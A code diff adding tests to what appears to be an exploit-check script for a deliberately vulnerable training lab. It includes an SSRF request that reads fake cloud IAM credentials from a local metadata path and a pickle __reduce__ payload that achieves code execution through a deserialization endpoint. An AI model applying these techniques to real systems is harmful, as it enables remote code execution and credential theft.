@@ -173,6 +173,43 @@ def main() -> int:
                        headers={"Cookie": f"sid={alice_sid}"})
     check("lfi_missing_404", status == 404, f"status={status}")
 
+    # 16) SSRF -> 假元数据（B 链 3）：服务端代取本机元数据端点
+    md_url = "http://127.0.0.1:8080/latest/meta-data/iam/security-credentials/lab-role"
+    status, raw, _ = req("GET", "/api/fetch?url=" + urllib.parse.quote(md_url, safe=""),
+                         headers={"Cookie": f"sid={alice_sid}"})
+    body = raw.decode(errors="replace")
+    check("ssrf_to_metadata", status == 200 and "FAKE-AKIA-LAB-0001" in body,
+          f"status={status} body={body[:100]}")
+
+    # 17) 元数据端点本身可访问（正向对照，说明 SSRF 拿到的不是幻觉）
+    status, raw, _ = req("GET", "/latest/meta-data/iam/security-credentials/lab-role")
+    check("metadata_endpoint_direct", status == 200 and b"SecretAccessKey" in raw,
+          f"status={status}")
+
+    # 18) SSRF 缺参数 → 400（负向对照）
+    status, _, _ = req("GET", "/api/fetch", headers={"Cookie": f"sid={alice_sid}"})
+    check("ssrf_requires_url", status == 400, f"status={status}")
+
+    # 19) 反序列化 RCE（B 链 2）：pickle 的 __reduce__ 执行 eval("6*7")
+    import base64 as _b64
+    import pickle
+
+    class _Eval:
+        def __reduce__(self):
+            return (eval, ("6*7",))
+
+    payload = _b64.b64encode(pickle.dumps(_Eval()))
+    status, raw, _ = req("POST", "/api/deserialize", payload,
+                         {"Cookie": f"sid={alice_sid}", "Content-Type": "application/octet-stream"})
+    check("deser_executes", status == 200 and b'"result": "42"' in raw.replace(b'"42"', b'"42"'),
+          f"status={status} body={raw[:80]}")
+
+    # 20) 反序列化坏数据 → ok=False（负向对照，不能崩）
+    status, raw, _ = req("POST", "/api/deserialize", b"not-a-pickle",
+                         {"Cookie": f"sid={alice_sid}"})
+    check("deser_bad_payload_survives", status == 200 and b'"ok": false' in raw,
+          f"status={status}")
+
     failed = [name for name, ok, _ in results if not ok]
     print(f"\n{len(results) - len(failed)}/{len(results)} passed")
     if failed:
